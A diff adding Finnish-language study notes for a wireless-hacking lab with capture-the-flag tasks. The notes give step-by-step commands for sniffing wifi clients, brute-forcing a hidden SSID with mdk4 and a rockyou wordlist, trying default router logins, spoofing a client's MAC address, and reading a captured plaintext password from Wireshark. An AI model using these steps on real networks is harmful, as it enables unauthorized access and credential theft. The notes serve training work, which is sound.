@@ -56,6 +56,277 @@
     </ul>
 
     <h3>h5 Labratakki</h2>
+
+    <p>Verkkolikenteen tallentaminen: <code>tcpdump -i h3-eth0 -w capture.pcap</code> (Korvaa tarvittaessa verkkokortti ja muuta tiedoston nimi).</p>
+
+    <p>ARP-taulun näyttäminen: <code>arp -n</code>.</p>
+
+    <p>TCP SYN -Flood hyökkäyksen todentaminen: <code>tcp.flags.syn == 1 && tcp.flags.ack == 0</code>.</p>
+
+    <h3>Wifi</h3>
+    
+    <h4>Tehtävä 2 – WLAN-asiakkaan MAC-osoite</h3>
+    
+    <p><strong>Tavoite:</strong> Selvitä wifi-IT-verkkoon liittyneen asiakkaan MAC-osoite.</p>
+    
+    <ol>
+      <li>Tarkista langattomat verkkoliitännät:
+        <pre><code>iw dev</code></pre>
+      </li>
+      <li>Etsi tulosteesta wlan70. Sen tyypin pitää olla monitor.</li>
+      <li>Käynnistä WLAN-liikenteen kuuntelu:
+        <pre><code>sudo airodump-ng wlan70</code></pre>
+      </li>
+      <li>Etsi tulosteesta wifi-IT-verkko.</li>
+      <li>Lue asiakkaan MAC-osoite STATION-sarakkeesta.</li>
+    </ol>
+    
+    <p><strong>Muista:</strong></p>
+    <ul>
+      <li>BSSID = tukiaseman MAC-osoite.</li>
+      <li>ESSID = WLAN-verkon nimi.</li>
+      <li>STATION = asiakkaan MAC-osoite.</li>
+    </ul>
+    
+    <h4>Tehtävä 3 – Probe-tiedon selvittäminen</h3>
+    
+    <p><strong>Tavoite:</strong> Selvitä, mitä WLAN-verkkoa tietty laite etsii.</p>
+    
+    <ol>
+      <li>Käynnistä WLAN-liikenteen kuuntelu:
+        <pre><code>sudo airodump-ng wlan70</code></pre>
+      </li>
+      <li>Etsi MAC-osoite:
+        <pre><code>78:C1:A7:BF:72:46</code></pre>
+      </li>
+      <li>Tarkastele tulosteen alaosaa.</li>
+      <li>Etsi kyseisen laitteen Probe-tieto.</li>
+      <li>Kirjaa löydetty verkon nimi.</li>
+    </ol>
+    
+    <p><strong>Muista:</strong> Probe kertoo, mitä WLAN-verkkoa laite etsii.</p>
+    
+    <h4>Tehtävä 4 – Piilotetun WLAN-verkon nimen selvittäminen</h3>
+    
+    <p><strong>Tavoite:</strong> Selvitä piilotetun tukiaseman ESSID.</p>
+    
+    <p><strong>Vaihe 1: Luo sanalista</strong></p>
+    
+    <pre><code>sudo cat /root/rockyou-top100000.txt | awk '{print "wifi-" $1}' > ~/wifi-rockyou.txt</code></pre>
+    
+    <p>Komento lisää jokaisen sanalistan rivin alkuun wifi- ja tallentaa uuden listan tiedostoon wifi-rockyou.txt.</p>
+    
+    <p><strong>Vaihe 2: Käynnistä mdk4</strong></p>
+    
+    <pre><code>sudo mdk4 wlan70 p -t F0:9F:C2:6A:88:26 -f /root/wifi-rockyou.txt</code></pre>
+    
+    <p><strong>Komennon osat:</strong></p>
+    <ul>
+      <li>wlan70 = käytettävä verkkoliitäntä.</li>
+      <li>p = probe-tila.</li>
+      <li>-t = kohteen BSSID.</li>
+      <li>-f = käytettävä sanalista.</li>
+    </ul>
+    
+    <p><strong>Vaihe 3: Selvitä vastaus</strong></p>
+    <ol>
+      <li>Anna työkalun suorittaa etsintä harjoitusympäristössä.</li>
+      <li>Etsi tulosteesta löytynyt ESSID.</li>
+    </ol>
+    
+    <h4>Tehtävä 5 – Piilotetun tukiaseman reitittimen flag</h3>
+    
+    <p><strong>Tavoite:</strong> Muodosta yhteys wifi-free-verkkoon ja etsi reitittimen flag.</p>
+    
+    <p><strong>Vaihe 1: Luo asetustiedosto</strong></p>
+    
+    <pre><code>sudo nano free.conf</code></pre>
+    
+    <p>Lisää tiedostoon:</p>
+    
+    <pre><code>network={
+        ssid="wifi-free"
+        key_mgmt=NONE
+        scan_ssid=1
+    }</code></pre>
+    
+    <p>Tallenna tiedosto Ctrl + O, Enter ja poistu Ctrl + X.</p>
+    
+    <p><strong>Vaihe 2: Muodosta WLAN-yhteys</strong></p>
+    
+    <pre><code>sudo wpa_supplicant -Dnl80211 -iwlan2 -c /root/free.conf</code></pre>
+    
+    <p><strong>Vaihe 3: Hae IP-osoite</strong></p>
+    
+    <pre><code>sudo dhclient wlan2 -v</code></pre>
+    
+    <p><strong>Vaihe 4: Avaa reitittimen kirjautumissivu</strong></p>
+    
+    <pre><code>http://192.168.16.1/login.php</code></pre>
+    
+    <p>Kokeile oletustunnuksia:</p>
+    <ul>
+      <li>Käyttäjätunnus: admin</li>
+      <li>Salasana: admin</li>
+    </ul>
+    
+    <p><strong>Vaihe 5: Etsi flag</strong></p>
+    <p>Kirjaudu sisään ja etsi flag reitittimen hallintasivulta.</p>
+    
+    <h4>Tehtävä 6 – WiFi-Guest-verkon reitittimen flag</h3>
+    
+    <p><strong>Tavoite:</strong> Selvitä asiakkaan MAC-osoite, vaihda oma MAC-osoite, tallenna WLAN-liikennettä ja etsi kirjautumistiedot Wiresharkista.</p>
+    
+    <h4>Vaihe 1: Luo WLAN-asetustiedosto</h4>
+    
+    <pre><code>sudo nano open.conf</code></pre>
+    
+    <p>Lisää tiedostoon:</p>
+    
+    <pre><code>network={
+        ssid="wifi-guest"
+        key_mgmt=NONE
+    }</code></pre>
+    
+    <p>Tallenna Ctrl + O, Enter ja poistu Ctrl + X.</p>
+    
+    <h4>Vaihe 2: Muodosta WLAN-yhteys</h4>
+    
+    <pre><code>sudo wpa_supplicant -Dnl80211 -iwlan2 -c open.conf</code></pre>
+    
+    <p>Avaa toinen komentokehote ja hae IP-osoite:</p>
+    
+    <pre><code>dhclient -v wlan2</code></pre>
+    
+    <p>Avaa selaimessa:</p>
+    
+    <pre><code>http://192.168.10.1</code></pre>
+    
+    <p>Kirjautumissivu avautuu.</p>
+    
+    <h4>Vaihe 3: Selvitä verkkoon liittyneen asiakkaan MAC-osoite</h4>
+    
+    <p>Käynnistä monitor mode:</p>
+    
+    <pre><code>sudo airmon-ng start wlan0</code></pre>
+    
+    <p>Käynnistä WLAN-liikenteen kuuntelu:</p>
+    
+    <pre><code>sudo airodump-ng wlan0mon</code></pre>
+    
+    <ol>
+      <li>Etsi wifi-guest-verkon tukiasema.</li>
+      <li>Etsi siihen liittynyt asiakas STATION-sarakkeesta.</li>
+      <li>Kirjaa asiakkaan MAC-osoite muistiin.</li>
+    </ol>
+    
+    <p>Harjoituksessa löydetty MAC-osoite oli:</p>
+    
+    <pre><code>B0:72:BF:44:B0:49</code></pre>
+    
+    <h5>Vaihe 4: Vaihda oma MAC-osoite</h4>
+    
+    <p>Pysäytä Network Manager:</p>
+    <pre><code>sudo systemctl stop NetworkManager</code></pre>
+    
+    <p>Aseta wlan2-liitäntä alas:</p>
+    <pre><code>sudo ip link set wlan2 down</code></pre>
+    
+    <p>Vaihda MAC-osoite:</p>
+    <pre><code>sudo macchanger -m B0:72:BF:44:B0:49 wlan2</code></pre>
+    
+    <p>Käynnistä wlan2 uudelleen:</p>
+    <pre><code>sudo ip link set wlan2 up</code></pre>
+    
+    <p>Hae IP-osoite uudelleen:</p>
+    <pre><code>sudo dhclient -v wlan2</code></pre>
+    
+    <h5>Vaihe 5: Tallenna WLAN-liikenne</h4>
+    
+    <p>Käynnistä liikenteen tallennus:</p>
+    
+    <pre><code>sudo airodump-ng wlan0mon --manufacturer --wps --band abg -c 6 -w scan1.cap</code></pre>
+    
+    <ul>
+      <li>--manufacturer = näyttää valmistajatietoja.</li>
+      <li>--wps = näyttää WPS-tietoja.</li>
+      <li>--band abg = valitsee tuetut taajuusalueet.</li>
+      <li>-c 6 = kuuntelee kanavaa 6.</li>
+      <li>-w scan1.cap = tallentaa liikenteen tiedostoon.</li>
+    </ul>
+    
+    <p>Anna tallennuksen pyöriä riittävän kauan ja lopeta se Ctrl + C -näppäimillä.</p>
+    
+    <h5>Vaihe 6: Etsi kirjautumistiedot Wiresharkista</h4>
+    
+    <ol>
+      <li>Avaa scan1.cap Wiresharkissa.</li>
+      <li>Kirjoita display filter -kenttään:
+        <pre><code>http</code></pre>
+      </li>
+      <li>Selaa HTTP-paketteja.</li>
+      <li>Etsi POST-pyyntö osoitteeseen /login.php.</li>
+      <li>Valitse paketti ja avaa Hypertext Transfer Protocol -kohta.</li>
+      <li>Etsi HTML Form URL Encoded -osio.</li>
+      <li>Lue Username- ja Password-kenttien arvot.</li>
+    </ol>
+    
+    <p><strong>Harjoituksessa löytyneet kirjautumistiedot:</strong></p>
+    <ul>
+      <li>Username: free2</li>
+      <li>Password: 5LqwccmTg6C39y</li>
+    </ul>
+    
+    <h5>Vaihe 7: Kirjaudu reitittimeen ja etsi flag</h4>
+    
+    <p>Avaa selaimessa:</p>
+    
+    <pre><code>https://192.168.10.1/login.php</code></pre>
+    
+    <ol>
+      <li>Syötä Wiresharkista löytämäsi käyttäjätunnus.</li>
+      <li>Syötä löytämäsi salasana.</li>
+      <li>Kirjaudu sisään.</li>
+      <li>Etsi flag reitittimen hallintasivulta.</li>
+    </ol>
+    
+    <h3>H6 – Tärkeimmät WiFi-käsitteet</h3>
+    
+    <table>
+      <tr>
+        <th>Käsite</th>
+        <th>Merkitys</th>
+      </tr>
+      <tr>
+        <td>BSSID</td>
+        <td>Tukiaseman MAC-osoite</td>
+      </tr>
+      <tr>
+        <td>ESSID</td>
+        <td>WLAN-verkon nimi</td>
+      </tr>
+      <tr>
+        <td>STATION</td>
+        <td>Verkkoon liittyneen asiakkaan MAC-osoite</td>
+      </tr>
+      <tr>
+        <td>Probe</td>
+        <td>Asiakkaan etsimä WLAN-verkko</td>
+      </tr>
+      <tr>
+        <td>Monitor mode</td>
+        <td>WLAN-liikenteen kuuntelutila</td>
+      </tr>
+      <tr>
+        <td>DHCP</td>
+        <td>IP-osoitteen automaattinen hakeminen</td>
+      </tr>
+      <tr>
+        <td>HTTP POST</td>
+        <td>Lomakedatan lähettäminen palvelimelle</td>
+      </tr>
+    </table>
+
     
     <h2>Lähteet</h2>
     <ul>
